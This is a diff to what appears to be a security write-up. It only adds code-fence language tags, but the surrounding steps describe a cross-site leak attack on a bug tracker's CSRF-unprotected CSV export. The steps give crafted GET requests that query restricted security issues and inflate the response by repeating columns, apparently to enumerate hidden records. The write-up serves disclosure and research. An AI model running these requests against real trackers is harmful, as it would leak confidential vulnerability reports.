@@ -25,7 +25,7 @@ records → word-by-word enumeration.
 
 ### Step 1: Confirm CSRF-unprotected export endpoint
 
-```
+```http
 GET https://bugs.target.example.com/p/<project>/issues/csv?can=1&q=Restrict=View-SecurityTeam&colspec=ID
 ```
 
@@ -36,13 +36,13 @@ No CSRF token required → cross-origin fetch executes using victim's session.
 Common names: `colspec`, `columns`, `fields`, `select`, `include`. Test repeated
 column:
 
-```
+```http
 GET https://bugs.target.example.com/p/<project>/issues/csv?can=1&q=<term>&colspec=Summary+Summary+Summary
 ```
 
 ### Step 3: Inflate response to MB scale
 
-```
+```text
 ?can=1&q=<search_term>&colspec=ID+Summary+Summary+Summary+[...Summary repeated 100x]
 ```
 
